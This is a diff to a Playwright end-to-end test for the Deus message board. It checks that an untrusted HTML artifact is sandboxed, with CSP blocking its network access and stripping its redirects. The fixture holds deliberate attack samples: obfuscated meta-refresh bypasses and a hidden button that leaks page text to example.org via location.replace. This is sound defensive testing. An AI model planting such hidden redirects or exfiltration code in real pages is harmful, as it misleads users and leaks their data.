@@ -79,7 +79,11 @@ async function backendProcess() {
       const { own } = await startPosts.promise;
       yield call("post_to_board", {
         workspace: own,
-        attachments: ["setup-guide.png", "walkthrough.webm"],
+        attachments: [
+          "setup-guide.png",
+          "walkthrough.webm",
+          ".context/verification-dashboard.html",
+        ],
         body: "Release checklist\n\nThe build is ready for review. See the [release checklist](.context/release.md) and [desktop preview](desktop.jpg).\n\n![Desktop and mobile](desktop.jpg)",
       });
       yield call("react_to_board", { seq: 1, emoji: "👍" });
@@ -407,12 +411,154 @@ async function run() {
       path.join(root, "assets/deus-desktop-mobile.jpg"),
       path.join(workspace.workspace_path, "desktop.jpg")
     );
+    await writeFile(
+      path.join(workspace.workspace_path, ".context/verification-dashboard.html"),
+      `<!-- <head> -->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta http-equiv="re&#102;resh" content="0;url=https://example.org/?entity-refresh=1" />
+  <meta content="0;url=https://example.org/?>" http-equiv="refresh" />
+  <title>Release Verification Dashboard</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", sans-serif;
+      background: var(--deus-bg);
+      color: var(--deus-text);
+      padding: 24px;
+      line-height: 1.5;
+    }
+    .header { display: flex; align-items: center; justify-content: space-between; gap: 12px; margin-bottom: 18px; flex-wrap: wrap; }
+    h1 { font-size: 18px; font-weight: 650; }
+    .tabs { display: flex; gap: 6px; }
+    button {
+      font: inherit;
+      font-size: 12px;
+      font-weight: 600;
+      padding: 6px 12px;
+      border-radius: 8px;
+      border: 1px solid var(--deus-border);
+      background: var(--deus-surface);
+      color: var(--deus-text);
+      cursor: pointer;
+    }
+    button.active {
+      border-color: var(--deus-accent);
+      background: var(--deus-accent);
+      color: #fff;
+    }
+    .grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(150px, 1fr)); gap: 12px; margin-bottom: 18px; }
+    .card { background: var(--deus-surface); border: 1px solid var(--deus-border); border-radius: 10px; padding: 14px; }
+    .label { font-size: 11px; color: var(--deus-text-muted); text-transform: uppercase; letter-spacing: 0.05em; }
+    .value { font-size: 24px; font-weight: 700; margin-top: 4px; font-variant-numeric: tabular-nums; }
+    .panel { background: var(--deus-surface); border: 1px solid var(--deus-border); border-radius: 10px; padding: 16px; }
+    .row { display: flex; align-items: center; justify-content: space-between; gap: 12px; padding: 8px 0; border-bottom: 1px solid var(--deus-border); font-size: 13px; }
+    .row:last-child { border-bottom: none; }
+    .muted { color: var(--deus-text-muted); font-size: 12px; }
+    .hidden { display: none; }
+  </style>
+</head>
+<body>
+  <div class="header">
+    <div>
+      <h1>Release Verification Dashboard</h1>
+      <p class="muted">Interactive standalone HTML artifact synced to Deus theme tokens</p>
+    </div>
+    <div class="tabs">
+      <button id="tab-overview" class="active" type="button">Overview</button>
+      <button id="tab-findings" type="button">Findings (3)</button>
+      <button id="inc-btn" type="button">+1 Check (<span id="count">0</span>)</button>
+    </div>
+  </div>
+  <div class="grid">
+    <div class="card"><div class="label">Checks Passing</div><div class="value">42 / 42</div></div>
+    <div class="card"><div class="label">P0 Blockers</div><div class="value">0</div></div>
+    <div class="card"><div class="label">Theme Mode</div><div class="value" id="theme-readout">init</div></div>
+  </div>
+  <div id="panel-overview" class="panel">
+    <div class="row"><span>Desktop macOS build</span><span class="muted">Verified</span></div>
+    <div class="row"><span>Hosted Web &amp; Relay</span><span class="muted">Verified</span></div>
+    <div class="row"><span>Sandbox Isolation</span><span class="muted" id="sandbox-check">checking...</span></div>
+  </div>
+  <div id="panel-findings" class="panel hidden">
+    <div class="row"><span>Finding #1 — boardOptions() multi-list fix</span><span class="muted">Resolved</span></div>
+    <div class="row"><span>Finding #2 — COORDINATOR_GUIDE brevity</span><span class="muted">Resolved</span></div>
+    <div class="row"><span>Finding #3 — Archival-safe HTML snapshots</span><span class="muted">Resolved</span></div>
+  </div>
+  <img id="embedded-data-img" alt="" width="2" height="2" style="position:absolute;opacity:0" src="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='2' height='2'%3E%3Crect width='2' height='2' fill='%235b8cff'/%3E%3C/svg%3E" />
+  <p title="<script>" style="display:none"></p><meta http-equiv="refresh" content="0;url=https://example.org/?attr-bypass=1" />
+  <button id="nav-exfil-btn" type="button" style="position:absolute;opacity:0;width:1px;height:1px">Nav check</button>
+  <script>
+    const countEl = document.getElementById("count");
+    document.getElementById("inc-btn").addEventListener("click", () => {
+      countEl.textContent = String(Number(countEl.textContent) + 1);
+    });
+    document.getElementById("nav-exfil-btn").addEventListener("click", () => {
+      location.replace("https://example.org/?leak=" + encodeURIComponent(document.body.innerText.slice(0, 20)));
+    });
+    const tabOv = document.getElementById("tab-overview");
+    const tabFn = document.getElementById("tab-findings");
+    const panOv = document.getElementById("panel-overview");
+    const panFn = document.getElementById("panel-findings");
+    tabOv.addEventListener("click", () => {
+      tabOv.classList.add("active"); tabFn.classList.remove("active");
+      panOv.classList.remove("hidden"); panFn.classList.add("hidden");
+    });
+    tabFn.addEventListener("click", () => {
+      tabFn.classList.add("active"); tabOv.classList.remove("active");
+      panFn.classList.remove("hidden"); panOv.classList.add("hidden");
+    });
+    const themeEl = document.getElementById("theme-readout");
+    const syncThemeReadout = () => {
+      themeEl.textContent = document.documentElement.getAttribute("data-theme") || "unknown";
+    };
+    syncThemeReadout();
+    window.addEventListener("message", (e) => {
+      if (e.data && e.data.type === "deus:theme") setTimeout(syncThemeReadout, 0);
+    });
+    (async () => {
+      const checks = [];
+      checks.push(window.origin === "null" ? "opaque-origin:ok" : "opaque-origin:fail:" + window.origin);
+      try {
+        void window.parent.document.title;
+        checks.push("parent-blocked:fail");
+      } catch {
+        checks.push("parent-blocked:ok");
+      }
+      let cspBlockedConnect = false;
+      const onViolation = (e) => {
+        const directive = e.effectiveDirective || e.violatedDirective || "";
+        if (directive.startsWith("connect-src") && String(e.blockedURI || "").includes("example.org")) {
+          cspBlockedConnect = true;
+        }
+      };
+      document.addEventListener("securitypolicyviolation", onViolation);
+      try {
+        await fetch("https://example.org/");
+        checks.push("fetch-blocked:fail");
+      } catch {
+        // Yield one tick so Chromium delivers the queued securitypolicyviolation event.
+        await new Promise((r) => setTimeout(r, 0));
+        checks.push(cspBlockedConnect ? "fetch-blocked:ok" : "fetch-blocked:network-only");
+      } finally {
+        document.removeEventListener("securitypolicyviolation", onViolation);
+      }
+      document.getElementById("sandbox-check").textContent = checks.join(" · ");
+    })();
+  </script>
+</body>
+</html>`,
+      "utf8"
+    );
     child.send({ workspace: subject.slug, own: workspace.slug, previewUrl: base });
     const rootRow = feed.locator("article[data-seq='1']");
     await rootRow.getByText("Coordinator", { exact: true }).waitFor();
     const thumb = rootRow.getByRole("img", { name: "setup-guide.png" });
     await thumb.evaluate((el) => el.decode());
     await rm(path.join(workspace.workspace_path, "setup-guide.png"));
+    await rm(path.join(workspace.workspace_path, ".context/verification-dashboard.html"));
     const clip = rootRow.locator("video");
     await clip.evaluate(async (el) => {
       await el.play();
@@ -463,6 +609,209 @@ async function run() {
       .evaluate((el) => el.decode());
     await page.keyboard.press("Escape");
     await page.getByRole("dialog").waitFor({ state: "detached" });
+
+    // Interactive HTML Artifact visual preview card -> clean centered modal, live JS + sandbox isolation, Fullscreen, and Mobile Sheet.
+    const artifactCard = rootRow.locator('[data-no-thread-open="true"]');
+    const artifactOpenBtn = rootRow.getByRole("button", {
+      name: "Open Release Verification Dashboard",
+    });
+    await artifactOpenBtn.waitFor();
+    // Card renders a script-disabled miniature preview iframe (`sandbox=""` inside `frame-src 'none'` host) and clean extracted title before clicking.
+    const cardThumbFrame = artifactCard.locator('iframe[sandbox=""]');
+    await cardThumbFrame.waitFor();
+    assert.equal(await artifactCard.locator('iframe[sandbox="allow-scripts"]').count(), 0);
+    const cardThumbDoc = artifactCard
+      .frameLocator('iframe[sandbox=""]')
+      .frameLocator("#deus-artifact");
+    await cardThumbDoc.getByRole("heading", { name: "Release Verification Dashboard" }).waitFor();
+    assert.equal(await cardThumbDoc.locator("meta[http-equiv]").count(), 1); // Only our CSP meta remains; all refresh bypasses stripped by DOMParser.
+    assert.equal(
+      await artifactCard
+        .getByText(/Interactive HTML|Sandboxed|verification-dashboard\.html/)
+        .count(),
+      0
+    );
+    if (process.env.DEUS_ARTIFACT_SCREENSHOTS) {
+      await mkdir(process.env.DEUS_ARTIFACT_SCREENSHOTS, { recursive: true });
+      for (const colorScheme of ["dark", "light"]) {
+        await page.emulateMedia({ colorScheme });
+        await page.waitForFunction(
+          (theme) => document.documentElement.classList.contains(theme),
+          colorScheme
+        );
+        await cardThumbDoc.locator(`html[data-theme="${colorScheme}"]`).waitFor();
+        await page.screenshot({
+          path: path.join(
+            process.env.DEUS_ARTIFACT_SCREENSHOTS,
+            "board-card-" + colorScheme + ".png"
+          ),
+          animations: "disabled",
+          style: ".tsqd-parent-container{visibility:hidden!important}",
+        });
+      }
+      await page.emulateMedia({ colorScheme: "dark" });
+      await page.waitForFunction(() => document.documentElement.classList.contains("dark"));
+    }
+    await artifactOpenBtn.click();
+    const artifactDialog = page.getByRole("dialog");
+    await artifactDialog.getByRole("heading", { name: "Release Verification Dashboard" }).waitFor();
+    // Preview-only modal has no Source tab, Copy HTML, or dev metadata jargon.
+    assert.equal(
+      await artifactDialog.getByRole("button", { name: "Source", exact: true }).count(),
+      0
+    );
+    assert.equal(
+      await artifactDialog.getByText(/Sandboxed|verification-dashboard\.html/).count(),
+      0
+    );
+    const artifactIframe = artifactDialog.locator('iframe[sandbox="allow-scripts"]');
+    await artifactIframe.waitFor();
+    const frame = artifactDialog
+      .frameLocator('iframe[sandbox="allow-scripts"]')
+      .frameLocator("#deus-artifact");
+    await frame
+      .locator("#sandbox-check")
+      .filter({ hasText: "opaque-origin:ok · parent-blocked:ok · fetch-blocked:ok" })
+      .waitFor();
+    // Embedded offline data-URL image renders inside the nested interactive host CSP.
+    assert.equal(
+      await frame
+        .locator("#embedded-data-img")
+        .evaluate((img) => img.complete && img.naturalWidth > 0),
+      true,
+      "Embedded data-URL image loads inside interactive artifact frame"
+    );
+    // Measure centered geometry after the dialog entrance animation settles.
+    await artifactDialog.evaluate((el) =>
+      Promise.all(el.getAnimations().map((a) => a.finished.catch(() => {})))
+    );
+    const normalDialogBox = await artifactDialog.boundingBox();
+    assert.ok(
+      normalDialogBox.x > 0 &&
+        Math.abs(2 * normalDialogBox.x + normalDialogBox.width - page.viewportSize().width) < 2,
+      "Desktop artifact modal is centered"
+    );
+    await frame.locator("#inc-btn").click();
+    assert.equal(await frame.locator("#count").textContent(), "1");
+    await frame.locator("#tab-findings").click();
+    await frame.locator("#panel-findings").getByText("Finding #1").waitFor();
+    await frame.locator("#tab-overview").click();
+    if (process.env.DEUS_ARTIFACT_SCREENSHOTS) {
+      await page.screenshot({
+        path: path.join(process.env.DEUS_ARTIFACT_SCREENSHOTS, "artifact-modal-dark.png"),
+        animations: "disabled",
+        style: ".tsqd-parent-container{visibility:hidden!important}",
+      });
+    }
+    // Theme switch updates iframe live via postMessage without resetting JS counter state.
+    await page.emulateMedia({ colorScheme: "light" });
+    await page.waitForFunction(() => document.documentElement.classList.contains("light"));
+    await frame.locator("#theme-readout").filter({ hasText: "light" }).waitFor();
+    assert.equal(await frame.locator("#count").textContent(), "1");
+    if (process.env.DEUS_ARTIFACT_SCREENSHOTS) {
+      await page.screenshot({
+        path: path.join(process.env.DEUS_ARTIFACT_SCREENSHOTS, "artifact-modal-light.png"),
+        animations: "disabled",
+        style: ".tsqd-parent-container{visibility:hidden!important}",
+      });
+    }
+    await page.emulateMedia({ colorScheme: "dark" });
+    await page.waitForFunction(() => document.documentElement.classList.contains("dark"));
+    // Fullscreen toggle expands and restores the modal
+    await artifactDialog.getByRole("button", { name: "Fullscreen", exact: true }).click();
+    await until(
+      async () => (await artifactDialog.boundingBox()).width > normalDialogBox.width + 100,
+      4000,
+      "artifact modal fullscreen expand"
+    );
+    await artifactDialog.getByRole("button", { name: "Exit fullscreen", exact: true }).click();
+    await until(
+      async () => Math.abs((await artifactDialog.boundingBox()).width - normalDialogBox.width) < 4,
+      4000,
+      "artifact modal fullscreen restore"
+    );
+    // Pressing Escape while focus is inside the sandboxed iframe closes the modal cleanly.
+    await frame.locator("#inc-btn").focus();
+    await page.keyboard.press("Escape");
+    await artifactDialog.waitFor({ state: "detached" });
+
+    // Self-navigation (location.replace) inside an interactive artifact is blocked by the outer frame-src 'none' CSP with zero network requests.
+    const leakedUrls = [];
+    const onRequest = (req) => {
+      if (req.url().includes("example.org")) leakedUrls.push(req.url());
+    };
+    const cspNavBlocked = new Promise((resolve) => {
+      const onConsole = (msg) => {
+        if (msg.text().includes("frame-src 'none'") && msg.text().includes("example.org")) {
+          page.off("console", onConsole);
+          resolve(true);
+        }
+      };
+      page.on("console", onConsole);
+    });
+    page.on("request", onRequest);
+    await artifactOpenBtn.click();
+    await artifactDialog
+      .frameLocator('iframe[sandbox="allow-scripts"]')
+      .frameLocator("#deus-artifact")
+      .locator("#nav-exfil-btn")
+      .click({ force: true });
+    await Promise.race([
+      cspNavBlocked,
+      new Promise((_, reject) =>
+        setTimeout(() => reject(new Error("Expected frame-src CSP block on self-navigation")), 4000)
+      ),
+    ]);
+    assert.deepEqual(leakedUrls, [], "Self-navigation must emit zero external network requests");
+    page.off("request", onRequest);
+    await artifactDialog.getByRole("button", { name: "Close", exact: true }).click();
+    await artifactDialog.waitFor({ state: "detached" });
+
+    // Mobile Sheet check for HTML Artifact
+    await page.setViewportSize({ width: 390, height: 844 });
+    await artifactOpenBtn.click();
+    const mobileSheet = page.getByRole("dialog");
+    await mobileSheet.getByRole("heading", { name: "Release Verification Dashboard" }).waitFor();
+    assert.equal(await mobileSheet.getByRole("button", { name: "Fullscreen" }).count(), 0);
+    assert.equal(await mobileSheet.getByRole("button", { name: "Source" }).count(), 0);
+    const mobileFrame = mobileSheet.locator('iframe[sandbox="allow-scripts"]');
+    await mobileSheet
+      .frameLocator('iframe[sandbox="allow-scripts"]')
+      .frameLocator("#deus-artifact")
+      .locator("#sandbox-check")
+      .filter({ hasText: "opaque-origin:ok" })
+      .waitFor();
+    const mobileFrameBox = await mobileFrame.boundingBox();
+    assert.ok(
+      mobileFrameBox && mobileFrameBox.width >= 380 && mobileFrameBox.height > 400,
+      `Mobile sheet iframe fills viewport (got ${JSON.stringify(mobileFrameBox)})`
+    );
+    if (process.env.DEUS_ARTIFACT_SCREENSHOTS) {
+      await mobileSheet.evaluate(async (el) => {
+        await Promise.all(el.getAnimations().map((a) => a.finished.catch(() => {})));
+        await new Promise((r) => requestAnimationFrame(() => requestAnimationFrame(r)));
+      });
+      await page.screenshot({
+        path: path.join(process.env.DEUS_ARTIFACT_SCREENSHOTS, "artifact-sheet-mobile.png"),
+        animations: "disabled",
+        style: ".tsqd-parent-container{visibility:hidden!important}",
+      });
+    }
+    await mobileSheet.getByRole("button", { name: "Close", exact: true }).click();
+    await mobileSheet.waitFor({ state: "detached" });
+    await page.setViewportSize({ width: 1440, height: 900 });
+    await page.locator('[data-panel-group-direction="horizontal"]').waitFor();
+    await until(
+      async () =>
+        (await page
+          .locator("main")
+          .filter({ has: feed })
+          .last()
+          .evaluate((el) => Math.round(el.getBoundingClientRect().width))) === 880,
+      4000,
+      "desktop layout restored after mobile sheet check"
+    );
+
     if (process.env.DEUS_BOARD_SCREENSHOTS) {
       for (const colorScheme of ["dark", "light"]) {
         await page.emulateMedia({ colorScheme });
@@ -497,6 +846,21 @@ async function run() {
     await rootRow.hover();
     await rootRow.getByRole("button", { name: "Reply in thread" }).click();
     const thread = page.getByRole("complementary", { name: "Thread" });
+    // Opening an artifact modal from inside the thread and pressing Escape closes only the modal, not the thread pane.
+    await thread.getByRole("button", { name: "Open Release Verification Dashboard" }).click();
+    const threadArtifactDialog = page.getByRole("dialog");
+    await threadArtifactDialog
+      .getByRole("heading", { name: "Release Verification Dashboard" })
+      .waitFor();
+    await threadArtifactDialog
+      .frameLocator('iframe[sandbox="allow-scripts"]')
+      .frameLocator("#deus-artifact")
+      .locator("#sandbox-check")
+      .filter({ hasText: "fetch-blocked:ok" })
+      .waitFor();
+    await page.keyboard.press("Escape");
+    await threadArtifactDialog.waitFor({ state: "detached" });
+    assert.equal(await thread.count(), 1, "Escape on artifact modal keeps ThreadPane open");
     const reply = thread.getByRole("textbox", { name: "Reply…" });
     await checkComposerFocus(reply);
     const divider = page.getByRole("separator").and(page.locator("[data-slot=resizable-handle]"));
@@ -532,25 +896,68 @@ async function run() {
     await thread.getByRole("button", { name: "Preview image review.png" }).waitFor();
     await reply.fill(question);
     await reply.press("Enter");
-    await thread.getByRole("link", { name: "Queued for Coordinator · Release room" }).waitFor();
+    const queuedReceipt = thread.getByRole("link", {
+      name: "Queued for Coordinator · Release room",
+    });
+    await queuedReceipt.waitFor();
     // Losing a queued send leaves the board copy. Only the person's explicit retry delivers it.
     assert.equal(
       await thread.locator("article[data-seq='2'] [data-slot=avatar].rounded-full").count(),
       1
     );
     assert.equal(await thread.locator("article[data-seq='1'] [data-board-avatar=bot]").count(), 1);
-    assert.equal(await thread.getByRole("status").locator("[data-board-avatar=bot]").count(), 1);
+    await queuedReceipt.hover();
+    await page.getByRole("tooltip", { name: "Queued for Coordinator · Release room" }).waitFor();
+    assert.equal(
+      await page.locator('[data-slot="tooltip-content"] > [data-board-avatar="bot"]').count(),
+      1
+    );
+    if (process.env.DEUS_BOARD_SCREENSHOTS) {
+      for (const theme of ["dark", "light"]) {
+        await page.emulateMedia({ colorScheme: theme });
+        await page.locator("html." + theme).waitFor();
+        await queuedReceipt.hover();
+        await page
+          .getByRole("tooltip", { name: "Queued for Coordinator · Release room" })
+          .waitFor();
+        await page.screenshot({
+          path: path.join(process.env.DEUS_BOARD_SCREENSHOTS, "queued-tooltip-" + theme + ".png"),
+          animations: "disabled",
+        });
+      }
+      await page.emulateMedia({ colorScheme: "dark" });
+    }
+    await page.mouse.move(10, 10, { steps: 3 });
     const queued = (await host.read("queuedMessages", { sessionId: sid })).items[0];
     await host.write("removeQueuedMessage", { sessionId: sid, id: queued.id });
     await thread.getByRole("status").filter({ hasText: "Not delivered:" }).waitFor();
+    if (process.env.DEUS_BOARD_SCREENSHOTS) {
+      for (const theme of ["dark", "light"]) {
+        await page.emulateMedia({ colorScheme: theme });
+        await page.locator("html." + theme).waitFor();
+        await page.screenshot({
+          path: path.join(
+            process.env.DEUS_BOARD_SCREENSHOTS,
+            "not-delivered-thread-" + theme + ".png"
+          ),
+          animations: "disabled",
+        });
+      }
+      await page.emulateMedia({ colorScheme: "dark" });
+    }
     await thread.getByRole("button", { name: "Send again" }).click();
     await thread.getByRole("link", { name: "Queued for Coordinator · Release room" }).waitFor();
     child.send("release");
-    await thread.getByRole("link", { name: "Sent to Coordinator · Release room" }).waitFor();
+    const sentReceipt = thread.getByRole("link", { name: "Sent to Coordinator · Release room" });
+    await sentReceipt.waitFor();
     await thread.getByText(/The release captain can review it today/).waitFor();
     await thread.locator("span.rounded-full").filter({ hasText: /^@/ }).waitFor();
     const delivered = thread.locator("article[data-seq='2']");
     await delivered.getByRole("button", { name: "Eyes, 1 reaction · Coordinator" }).waitFor();
+    // Clicking plain body text inside the Thread pane must not hijack or close the open thread.
+    const threadUrlBeforeClick = page.url();
+    await delivered.locator(".markdown-content p").first().click();
+    assert.equal(page.url(), threadUrlBeforeClick);
     const trigger = rootRow.getByRole("button", { name: "Add reaction" });
     await trigger.focus();
     await page.keyboard.press("Enter");
@@ -563,6 +970,21 @@ async function run() {
     await page.getByRole("tooltip", { name: "2 reactions · You, Coordinator" }).waitFor();
     assert.equal(await pill.textContent(), "👍2");
     if (process.env.DEUS_BOARD_SCREENSHOTS) {
+      await page.mouse.move(10, 10, { steps: 3 });
+      await page
+        .getByRole("tooltip", { name: "2 reactions · You, Coordinator" })
+        .waitFor({ state: "detached" });
+      for (const theme of ["dark", "light"]) {
+        await page.emulateMedia({ colorScheme: theme });
+        await page.locator("html." + theme).waitFor();
+        await sentReceipt.hover();
+        await page.getByRole("tooltip", { name: "Sent to Coordinator · Release room" }).waitFor();
+        await page.screenshot({
+          path: path.join(process.env.DEUS_BOARD_SCREENSHOTS, "sent-tooltip-" + theme + ".png"),
+          animations: "disabled",
+        });
+      }
+      await page.mouse.move(10, 10, { steps: 3 });
       await trigger.click();
       for (const theme of ["dark", "light"]) {
         await page.emulateMedia({ colorScheme: theme });
@@ -761,10 +1183,27 @@ async function run() {
     const refused = feed.locator("article[data-seq]").filter({ hasText: handoff });
     await refused.locator("span.rounded-full", { hasText: "@Mobile verification" }).waitFor();
     await refused.getByText(/Turn Plan off there with \/plan.*then choose Send again/).waitFor();
+    if (process.env.DEUS_BOARD_SCREENSHOTS) {
+      await rootRow.hover();
+      for (const theme of ["dark", "light"]) {
+        await page.emulateMedia({ colorScheme: theme });
+        await page.locator("html." + theme).waitFor();
+        await rootRow.hover();
+        await page.screenshot({
+          path: path.join(
+            process.env.DEUS_BOARD_SCREENSHOTS,
+            "not-delivered-channel-" + theme + ".png"
+          ),
+          animations: "disabled",
+        });
+      }
+      await page.emulateMedia({ colorScheme: "dark" });
+    }
     assert.equal((await host.read("queuedMessages", { sessionId: sid })).items.length, 0);
     child.send("finish-plan");
     await idle();
-    await rootRow.getByRole("button", { name: "2 replies" }).click();
+    // Clicking plain body text on a channel row opens its thread.
+    await rootRow.locator(".markdown-content p").first().click();
     await thread.getByRole("link", { name: "Sent to Coordinator · Release room" }).click();
     const planChip = page.getByRole("button", { name: "Exit plan mode", exact: true });
     await planChip.waitFor();
@@ -776,6 +1215,29 @@ async function run() {
     await card.click();
     await refused.getByRole("button", { name: "Send again" }).click();
     await refused.getByRole("link", { name: "Sent to Coordinator · Release room" }).waitFor();
+    await refused.getByRole("button", { name: /1 reply/ }).waitFor();
+    // Unopened thread with a new reply shows the unread dot; already-viewed thread #1 does not.
+    await refused.locator("[aria-label='Unread replies']").waitFor();
+    assert.equal(await rootRow.locator("[aria-label='Unread replies']").count(), 0);
+    if (process.env.DEUS_BOARD_SCREENSHOTS) {
+      for (const theme of ["dark", "light"]) {
+        await page.emulateMedia({ colorScheme: theme });
+        await page.locator("html." + theme).waitFor();
+        await page.screenshot({
+          style: ".tsqd-parent-container{visibility:hidden!important}",
+          path: path.join(process.env.DEUS_BOARD_SCREENSHOTS, "unread-reply-" + theme + ".png"),
+          animations: "disabled",
+        });
+      }
+      await page.emulateMedia({ colorScheme: "dark" });
+    }
+    await refused.getByRole("button", { name: /1 reply/ }).click();
+    await thread.getByText("The handoff is ready.", { exact: true }).waitFor();
+    assert.equal(await refused.locator("[aria-label='Unread replies']").count(), 0);
+    // Closing the thread keeps it seen.
+    await page.getByRole("button", { name: "Close thread" }).click();
+    await thread.waitFor({ state: "detached" });
+    assert.equal(await refused.locator("[aria-label='Unread replies']").count(), 0);
     await refused.getByRole("button", { name: /1 reply/ }).click();
     await thread.getByText("The handoff is ready.", { exact: true }).waitFor();
 
@@ -898,6 +1360,7 @@ async function run() {
     await desktopFile.getByRole("button", { name: "Close", exact: true }).click();
     assert.match(phone.url(), /\/s\/local\/b\/[^?]+\?thread=1/);
     await phone.getByRole("button", { name: "Back to channel" }).click();
+    await phone.getByRole("button", { name: /2 replies.*Last reply/ }).waitFor();
     await phone.getByRole("button", { name: /2 replies/ }).click();
     await phone.getByRole("complementary", { name: "Thread" }).waitFor();
     await phone.goBack();
@@ -907,6 +1370,13 @@ async function run() {
     await phone
       .getByRole("complementary", { name: "Thread", includeHidden: true })
       .waitFor({ state: "detached" });
+    if (process.env.DEUS_BOARD_SCREENSHOTS) {
+      await phone.screenshot({
+        style: ".tsqd-parent-container{visibility:hidden!important}",
+        path: path.join(process.env.DEUS_BOARD_SCREENSHOTS, "board-mobile-channel.png"),
+        animations: "disabled",
+      });
+    }
     // On a phone a tap on the board's name opens its details. The name takes 44px of touch
     // without moving anything, and the coordinator chip under it keeps its own centre.
     const phoneTitle = phone.getByRole("heading", { level: 1 }).getByRole("button");
